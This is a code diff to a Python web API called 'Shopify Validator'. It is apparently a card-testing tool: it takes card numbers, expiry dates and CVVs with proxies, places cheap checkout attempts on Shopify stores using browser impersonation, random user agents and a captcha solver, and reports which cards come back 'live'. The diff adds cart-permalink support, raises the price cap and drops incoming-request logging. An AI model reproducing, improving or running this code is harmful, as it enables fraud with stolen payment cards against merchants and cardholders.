@@ -10,6 +10,7 @@ Endpoints:
 
 Card formats:  cc|mm|yy|cvv  or  cc|mm|yyyy|cvv
 Proxy formats: ip:port  |  ip:port:user:pass  |  host:port:user:pass  |  scheme://...
+Site formats:  store.com  |  https://store.com  |  https://store.com/cart/12345:1
 """
 
 import asyncio
@@ -34,14 +35,11 @@ from fastapi.responses import JSONResponse, HTMLResponse
 from dotenv import load_dotenv
 load_dotenv()
 
-# ---------------------------------------------------------------------------
-# Configuration from environment
-# ---------------------------------------------------------------------------
 PORT             = int(os.environ.get("PORT", 8080))
 WORKERS          = int(os.environ.get("WORKERS", 1))
 CARDS_FILE       = os.environ.get("CARDS_FILE", "cards.txt")
-MAX_PRICE        = float(os.environ.get("MAX_PRICE", 5.0))
-SITE_CONCURRENCY = int(os.environ.get("SITE_CONCURRENCY", 15))
+MAX_PRICE        = float(os.environ.get("MAX_PRICE", 20.0))
+SITE_CONCURRENCY = int(os.environ.get("SITE_CONCURRENCY", 3))
 POOL_SIZE        = int(os.environ.get("POOL_SIZE", 500))
 POOL_PER_HOST    = int(os.environ.get("POOL_PER_HOST", 25))
 CONNECT_TIMEOUT  = float(os.environ.get("CONNECT_TIMEOUT", 8))
@@ -97,32 +95,6 @@ def _truncate(text: str, limit: int = 3000) -> str:
     if len(text) > limit:
         return text[:limit] + f"\n... [truncated {len(text) - limit} chars]"
     return text
-
-
-async def _log_incoming(request: "Request", response_body: bytes,
-                        status_code: int, elapsed_ms: float) -> None:
-    now    = datetime.datetime.now().strftime("%Y-%m-%d %H:%M:%S")
-    method = request.method
-    url    = str(request.url)
-    path   = request.url.path
-    params = dict(request.query_params)
-    client = request.client.host if request.client else "unknown"
-    try:
-        body_str = response_body.decode("utf-8", errors="replace")
-    except Exception:
-        body_str = "<binary>"
-    entry = (
-        f"\n{_SEP}\n"
-        f"[{now}]  INCOMING  {method} {url}\n"
-        f"Client   : {client}\n"
-        f"Path     : {path}\n"
-        f"Params   : {params}\n"
-        f"Status   : {status_code}\n"
-        f"Time     : {elapsed_ms:.1f}ms\n"
-        f"Response :\n{_truncate(body_str)}\n"
-        f"{_SEP}\n"
-    )
-    asyncio.create_task(_write_log(entry))
 
 
 async def _log_outgoing(method: str, url: str, req_body,
@@ -482,7 +454,6 @@ _site_semaphores: dict[str, asyncio.Semaphore] = defaultdict(
 )
 
 _product_cache: dict[str, dict] = {}
-
 _cards_cache: list[dict] = []
 _cards_loaded_at: float  = 0.0
 
@@ -492,8 +463,8 @@ async def lifespan(app: FastAPI):
     global _shared_session
     _shared_session = LoggedSession(AsyncSession(impersonate="chrome", timeout=REQUEST_TIMEOUT))
     _reload_cards()
-    log.warning("Shopify Validator API started pool=%d/host concurrency=%d/site keys=%d",
-                POOL_SIZE, SITE_CONCURRENCY, len(VALID_API_KEYS))
+    log.warning("Shopify Validator API started pool=%d/host concurrency=%d/site keys=%d max_price=$%.2f",
+                POOL_SIZE, SITE_CONCURRENCY, len(VALID_API_KEYS), MAX_PRICE)
     yield
     if _shared_session:
         res = _shared_session.close()
@@ -501,7 +472,7 @@ async def lifespan(app: FastAPI):
             await res
 
 
-app = FastAPI(title="Shopify Validator", version="3.3.0", lifespan=lifespan)
+app = FastAPI(title="Shopify Validator", version="3.5.0", lifespan=lifespan)
 
 app.add_middleware(
     CORSMiddleware,
@@ -710,6 +681,27 @@ def _parse_gql_errors(errors: list) -> str:
     return "GRAPHQL_ERROR"
 
 
+def _is_shopify_payments_gateway(pm: dict) -> bool:
+    """Detect Shopify Payments correctly by identifier, not display name."""
+    if not isinstance(pm, dict):
+        return False
+
+    identifier = str(pm.get("paymentMethodIdentifier") or "").strip().lower()
+    if identifier == "shopify_payments":
+        return True
+    if identifier.startswith("shopify_payments"):
+        return True
+    if identifier.startswith("shopify_"):
+        return True
+
+    for key in ("extensibilityDisplayName", "displayName", "name", "brand"):
+        val = str(pm.get(key) or "").lower()
+        if "shopify" in val and "payment" in val:
+            return True
+
+    return False
+
+
 def _make_session(proxy_str: Optional[str]) -> tuple[LoggedSession, bool]:
     proxy = _parse_proxy(proxy_str) if proxy_str else None
     proxies = {"http": proxy, "https": proxy} if proxy else None
@@ -863,7 +855,7 @@ async def _fetch_products(
             )
 
         if not best:
-            err = f"No products under ${max_price:.2f} and no alternatives"
+            err = f"No products available"
             _product_cache[hostname] = {"product": None, "candidates": [], "err": err, "ts": now}
             return None, [], err
 
@@ -911,6 +903,13 @@ async def validate_card(
     proxy    = _parse_proxy(proxy_str)
     ua       = random.choice(USER_AGENTS)
 
+    # ── Direct cart permalink detection ──
+    _path_lower = urlparse(ourl).path.lower()
+    _m_cart = re.search(r'/cart/(\d+):(\d+)', _path_lower)
+    is_cart_permalink = _m_cart is not None
+    permalink_variant_id = _m_cart.group(1) if _m_cart else None
+    permalink_quantity   = int(_m_cart.group(2)) if _m_cart else 1
+
     def _r(response: str, charged: str = "False", approved: str = "False",
            message: Optional[str] = None,
            is_site_error: Optional[bool] = None,
@@ -955,91 +954,123 @@ async def validate_card(
             state  = addr["zoneCode"]
             s_zip  = addr["postalCode"]
 
-            best, all_candidates, err = await _fetch_products(ourl, proxy_str)
-
-            if all_candidates:
-                candidates_under_max = [c for c in all_candidates if float(c.get("price", 999999)) <= effective_max_price]
+            if is_cart_permalink:
+                # ── PERMALINK MODE: variant is baked into the URL ──
+                variant_id    = permalink_variant_id
+                price         = "0.01"
+                product_title = "Cart Permalink"
+                all_candidates = []
+                cart_added = True
+                final_variant_id = variant_id
             else:
-                candidates_under_max = [best] if (best and float(best.get("price", 999999)) <= effective_max_price) else []
+                # ── NORMAL MODE: fetch products, pick cheapest ──
+                best, all_candidates, err = await _fetch_products(ourl, proxy_str)
 
-            if not variant_id:
-                if not candidates_under_max:
-                    return _r(f"NO_PRODUCT: {err or f'No products under ${effective_max_price:.2f}'}",
-                              message=err or "No products",
-                              is_site_error=True)
-                chosen_prod   = random.choice(candidates_under_max)
-                variant_id    = chosen_prod["variant_id"]
-                price         = chosen_prod["price"]
-                product_title = chosen_prod.get("title", "")
-            else:
-                matched = next(
-                    (c for c in (all_candidates or []) if str(c.get("variant_id")) == str(variant_id)),
-                    None,
-                )
-                if not matched:
-                    return _r(f"PRICE_OVER_MAX: variant {variant_id} is not available",
-                              message="Variant not found",
-                              is_site_error=True)
-                price         = matched["price"]
-                product_title = matched.get("title", "")
+                if all_candidates:
+                    candidates_under_max = [c for c in all_candidates if float(c.get("price", 999999)) <= effective_max_price]
+                else:
+                    candidates_under_max = [best] if (best and float(best.get("price", 999999)) <= effective_max_price) else []
 
-            try:
-                if float(price) > effective_max_price:
-                    return _r(f"PRICE_OVER_MAX: base price ${price} > ${effective_max_price:.2f}",
-                              message=f"${price} > ${effective_max_price:.2f}",
-                              is_site_error=True)
-            except (ValueError, TypeError):
-                pass
+                if not variant_id:
+                    if not candidates_under_max:
+                        cheapest_price = best.get("price", "N/A") if best else "N/A"
+                        return _r(f"PRICE_OVER_MAX: cheapest ${cheapest_price} > ${effective_max_price:.2f}",
+                                  message=f"Cheapest ${cheapest_price} > ${effective_max_price:.2f}",
+                                  is_site_error=True)
+                    chosen_prod   = random.choice(candidates_under_max)
+                    variant_id    = chosen_prod["variant_id"]
+                    price         = chosen_prod["price"]
+                    product_title = chosen_prod.get("title", "")
+                else:
+                    matched = next(
+                        (c for c in (all_candidates or []) if str(c.get("variant_id")) == str(variant_id)),
+                        None,
+                    )
+                    if not matched:
+                        return _r(f"PRICE_OVER_MAX: variant {variant_id} not in product list",
+                                  message="Variant not found",
+                                  is_site_error=True)
+                    price         = matched["price"]
+                    product_title = matched.get("title", "")
+
+                try:
+                    if float(price) > effective_max_price:
+                        return _r(f"PRICE_OVER_MAX: base price ${price} > ${effective_max_price:.2f}",
+                                  message=f"${price} > ${effective_max_price:.2f}",
+                                  is_site_error=True)
+                except (ValueError, TypeError):
+                    pass
+                cart_added = False
+                final_variant_id = None
 
             base_headers = {
                 "User-Agent":         ua,
                 "Accept":             "application/json, text/plain, */*",
                 "Accept-Language":    "en-US,en;q=0.9",
                 "Content-Type":       "application/json",
-                "Origin":             ourl,
-                "Referer":            f"{ourl}/",
+                "Origin":             f"https://{hostname}",
+                "Referer":            f"https://{hostname}/",
                 "sec-ch-ua":          '"Chromium";v="136", "Not_A.Brand";v="24"',
                 "sec-ch-ua-mobile":   "?0",
                 "sec-ch-ua-platform": '"Windows"',
             }
 
-            cart_added = False
-            for payload, ct in [
-                (f"id={variant_id}&quantity=1",
-                 "application/x-www-form-urlencoded"),
-                (orjson.dumps({"items": [{"id": int(variant_id), "quantity": 1}]}),
-                 "application/json"),
-            ]:
+            if is_cart_permalink:
+                # ── PERMALINK MODE: GET the permalink URL, it redirects to checkout ──
                 try:
-                    r = await session.post(
-                        f"{ourl}/cart/add.js",
-                        data=payload,
-                        headers={**base_headers, "Content-Type": ct, "Accept": "application/json"},
+                    cr = await session.get(
+                        ourl,
+                        allow_redirects=True,
+                        headers={**base_headers,
+                                 "Accept": "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8"},
                     )
-                    if r.status_code == 200:
-                        cart_added = True
-                        break
-                except Exception:
-                    continue
+                    checkout_url = str(cr.url)
+                    page_text    = cr.text
+                except (asyncio.TimeoutError, RequestsError):
+                    return _r("TIMEOUT", message="Permalink GET timed out", is_site_error=True)
+                except Exception as ex:
+                    return _r(f"CHECKOUT_FAILED: {type(ex).__name__}",
+                              message=str(ex)[:100],
+                              is_site_error=True)
+            else:
+                # ── NORMAL MODE: add to cart via /cart/add.js, then POST /checkout ──
+                cart_added = False
+                for payload, ct in [
+                    (f"id={variant_id}&quantity=1",
+                     "application/x-www-form-urlencoded"),
+                    (orjson.dumps({"items": [{"id": int(variant_id), "quantity": 1}]}),
+                     "application/json"),
+                ]:
+                    try:
+                        r = await session.post(
+                            f"https://{hostname}/cart/add.js",
+                            data=payload,
+                            headers={**base_headers, "Content-Type": ct, "Accept": "application/json"},
+                        )
+                        if r.status_code == 200:
+                            cart_added = True
+                            break
+                    except Exception:
+                        continue
 
-            if not cart_added:
-                return _r("CART_FAILED", message="Could not add to cart", is_site_error=True)
+                if not cart_added:
+                    return _r("CART_FAILED", message="Could not add to cart", is_site_error=True)
 
-            try:
-                cr = await session.post(
-                    f"{ourl}/checkout/",
-                    allow_redirects=True,
-                    headers={**base_headers,
-                             "Accept": "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8"},
-                )
-                checkout_url = str(cr.url)
-                page_text    = cr.text
-            except (asyncio.TimeoutError, RequestsError):
-                return _r("TIMEOUT", message="Checkout timed out", is_site_error=True)
-            except Exception as ex:
-                return _r(f"CHECKOUT_FAILED: {type(ex).__name__}",
-                          message=str(ex)[:100],
-                          is_site_error=True)
+                try:
+                    cr = await session.post(
+                        f"https://{hostname}/checkout/",
+                        allow_redirects=True,
+                        headers={**base_headers,
+                                 "Accept": "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8"},
+                    )
+                    checkout_url = str(cr.url)
+                    page_text    = cr.text
+                except (asyncio.TimeoutError, RequestsError):
+                    return _r("TIMEOUT", message="Checkout timed out", is_site_error=True)
+                except Exception as ex:
+                    return _r(f"CHECKOUT_FAILED: {type(ex).__name__}",
+                              message=str(ex)[:100],
+                              is_site_error=True)
 
             captcha_indicators = ('hcaptcha', 'recaptcha', 'turnstile',
                                   'cf-challenge', 'challenge-platform')
@@ -1097,7 +1128,7 @@ async def validate_card(
                 _extract(page_text, "ProductVariantMerchandise/", "&quot;") or
                 _extract(page_text, "ProductVariantMerchandise/", '&q') or
                 _extract(page_text, '"merchandiseId":"gid://shopify/ProductVariantMerchandise/', '"') or
-                str(variant_id)
+                str(final_variant_id)
             )
 
             for s, e in [
@@ -1161,7 +1192,7 @@ async def validate_card(
                 gql_headers["x-checkout-web-source-id"] = source_token
 
             merch_id_full   = f"gid://shopify/ProductVariantMerchandise/{merch_gid}"
-            variant_id_full = f"gid://shopify/ProductVariant/{variant_id}"
+            variant_id_full = f"gid://shopify/ProductVariant/{final_variant_id}"
 
             def _base_vars() -> dict:
                 return {
@@ -1364,25 +1395,21 @@ async def validate_card(
                 avail_lines = payment_data.get("availablePaymentLines") or []
                 for line in avail_lines:
                     pm = line.get("paymentMethod") or {}
-                    pid = pm.get("paymentMethodIdentifier")
-                    if pid:
-                        detected_gateway = (pm.get("extensibilityDisplayName") or
-                                            pm.get("name") or pm.get("brand") or
-                                            pm.get("displayName") or "Shopify Payments")
-                        if "shopify" in detected_gateway.lower() and "payments" in detected_gateway.lower():
-                            payment_identifier = pid
-                            gateway = detected_gateway
-                            price = f"{float(running_total) + shipping_amount + tax_amount:.2f}"
-                            try:
-                                if float(price) > MAX_PRICE:
-                                    return _r(
-                                        f"PRICE_OVER_MAX: total ${price} > ${MAX_PRICE:.2f}",
-                                        message=f"Total ${price} > ${MAX_PRICE:.2f}",
-                                        is_site_error=True
-                                    )
-                            except (ValueError, TypeError):
-                                pass
-                            break
+                    if _is_shopify_payments_gateway(pm):
+                        payment_identifier = pm.get("paymentMethodIdentifier")
+                        gateway = (pm.get("extensibilityDisplayName") or
+                                   pm.get("name") or "Shopify Payments")
+                        price = f"{float(running_total) + shipping_amount + tax_amount:.2f}"
+                        try:
+                            if float(price) > effective_max_price:
+                                return _r(
+                                    f"PRICE_OVER_MAX: total ${price} > ${effective_max_price:.2f}",
+                                    message=f"Total ${price} > ${effective_max_price:.2f}",
+                                    is_site_error=True
+                                )
+                        except (ValueError, TypeError):
+                            pass
+                        break
 
             if not payment_identifier:
                 return _r("NO_SHOPIFY_PAYMENTS_GATEWAY",
@@ -1464,10 +1491,10 @@ async def validate_card(
                         except (ValueError, TypeError):
                             pass
                         try:
-                            if float(price) > MAX_PRICE:
+                            if float(price) > effective_max_price:
                                 return _r(
-                                    f"PRICE_OVER_MAX: total ${price} > ${MAX_PRICE:.2f}",
-                                    message=f"Total ${price} > ${MAX_PRICE:.2f}",
+                                    f"PRICE_OVER_MAX: total ${price} > ${effective_max_price:.2f}",
+                                    message=f"Total ${price} > ${effective_max_price:.2f}",
                                     is_site_error=True
                                 )
                         except (ValueError, TypeError):
@@ -1824,7 +1851,7 @@ LIVE_RESPONSES = frozenset({
 
 @app.get("/shopify")
 async def shopify_route(
-    site:      str           = Query(..., description="Shopify store URL"),
+    site:      str           = Query(..., description="Shopify store URL or cart permalink"),
     cc:        Optional[str] = Query(None, description="cc|mm|yy|cvv or cc|mm|yyyy|cvv"),
     proxy:     Optional[str] = Query(None, description="ip:port or ip:port:user:pass"),
     max_price: Optional[float] = Query(None, description="Max product price override"),
@@ -1867,7 +1894,7 @@ async def shopify_route(
 
 @app.get("/check")
 async def check_route(
-    site:      str           = Query(..., description="Shopify store URL to check"),
+    site:      str           = Query(..., description="Shopify store URL or cart permalink"),
     card:      Optional[str] = Query(None, description="cc|mm|yy|cvv or cc|mm|yyyy|cvv"),
     proxy:     Optional[str] = Query(None, description="ip:port or ip:port:user:pass"),
     max_price: Optional[float] = Query(None, description="Max product price override"),
@@ -1976,4 +2003,7 @@ if __name__ == "__main__":
     print(f"[API] Swagger docs             -> http://0.0.0.0:{PORT}/docs")
     print(f"[API] API key required          -> key=oozaruhshop")
     print(f"[API] Captcha solver            -> ENABLED (realapi.dev)")
+    print(f"[API] MAX_PRICE                 -> ${MAX_PRICE:.2f}")
+    print(f"[API] SITE_CONCURRENCY          -> {SITE_CONCURRENCY}")
+    print(f"[API] Supports cart permalinks  -> YES")
     uvicorn.run(app, host="0.0.0.0", port=PORT, log_level="info")
